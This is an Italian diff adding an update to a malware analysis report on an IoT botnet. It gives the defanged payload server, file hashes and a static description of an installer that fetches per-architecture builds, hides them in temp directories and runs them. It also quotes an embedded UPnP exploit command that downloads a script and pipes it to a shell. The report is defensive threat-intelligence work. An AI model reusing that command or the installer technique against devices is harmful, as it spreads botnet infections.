@@ -89,3 +89,22 @@ Gli stessi nomi di scanner compaiono nel bot ARM della cartella 56: possibile co
 **Decompilazione.** `decompiled/kworkerd_payload_475d.c.xz` contiene le 1.110 funzioni del payload (libc statica inclusa; senza simboli non è stato possibile separare il codice applicativo) e `…indice_funzioni.tsv` l'elenco. Le stringhe sono offuscate con XOR a chiave singola: nel `.c` appaiono come costanti.
 
 **IOC aggiuntivo:** nessuno nuovo (il server `78[.]154[.]103[.]33:14296` era già noto).
+
+## Aggiornamento 2026-12-26: nuovo server dei payload `78[.]154[.]103[.]9:13751`
+
+Analisi solo statica (2026-12-28): nessun campione eseguito, nessun server contattato.
+
+| File | Dimensione | SHA-256 |
+|---|---:|---|
+| `65391f2332d27777_http_kworkerd-rcu` | 708804 B | `65391f2332d27777d60a9ee3c4de4d179504d29953e9de7401b667eb0f7a8c88` |
+| `eb791b3d3b4508b5_http_panel.sh` | 2436 B | `eb791b3d3b4508b556c8bb0b01e9387cf0a7e00c4a8bd26c259453a13bd71be2` |
+| `1edeb2329f5763d4_http_dns` | 1900 B | `1edeb2329f5763d4728676b825277a5cc15154b770c88f4c373419951577631c` |
+
+- **`http_panel.sh`** (2.436 B): installatore con `SRV="http://78[.]154[.]103[.]9:13751/dns"`; sceglie il nome della build da `uname -m` (`kworkerd` x86-64, `-cgroup` i486, `-events` x86, `-irq` ARMv4, `-irq-bal` ARMv5, `-softirq` ARMv6, `-blkcg` ARMv7/AArch64, `-rcu` MIPS little endian, `-netns`/`-netns-rt` MIPS big endian, `-writeback` PowerPC, `-crypto` SH4, `-scsi` m68k, `-mm` SPARC), la riscarica sempre (commento: "se la persistenza scatta, il bot è morto"), la salva nascosta (`.<nome>`) in `/dev/shm`, `/tmp`, `/var/system`, `/mnt`, `/var/tmp`, `/run` o `/dev`, la esegue e cancella lo script.
+- **`http_dns`** (1.900 B): indice di directory del server (`/dns/`, aperto) con le 14 build e le dimensioni (2026-12-25 14:25–14:26): `kworkerd` 168.564, `-blkcg` 476.620, `-cgroup` 152.668, `-crypto` 428.696, `-events` 155.760, `-irq` 489.956, `-irq-bal` 486.148, `-mm` 488.520, `-netns` 703.748, `-netns-rt` 666.852, `-rcu` 708.804, `-scsi` 470.660, `-softirq` 502.440, `-writeback` 477.892 byte.
+- **`65391f23…_http_kworkerd-rcu`** (708.804 B, MIPS little endian): stesso packer XOR delle altre build (payload a `0x2034`, 698.720 B), payload decifrato `8fc279b61de8ae74…` (ELF MIPS32 LE statico, (file locale non pubblicato), solo locale). Con XOR `0xd4` compare `http://78[.]154[.]103[.]9:13751/panel.sh`; gli scanner `hnap` e `zyxel` e i flood `ackflood`, `dnsflood`, `tcpflood` sono presenti come nelle build precedenti; il payload contiene anche l'exploit **UPnP `AddPortMapping`** (descrizione "syncthing") con comando `cd /var; rm -rf nig; wget %s -O- | sh` — lo stesso vettore Realtek già visto in YBot (cartella 56).
+- Il server precedente della cartella (`78[.]154[.]103[.]33:14296`, script `xwe.sh`) è sostituito da questo host nella stessa sottorete `/24`.
+
+Decompilato: `decompiled/kworkerd_payload_65391f.c.xz` (1.171 funzioni, incluse quelle della libc statica) e relativo indice.
+
+IOC: `78[.]154[.]103[.]9:13751`, percorsi `/dns/kworkerd*`, `/panel.sh`.
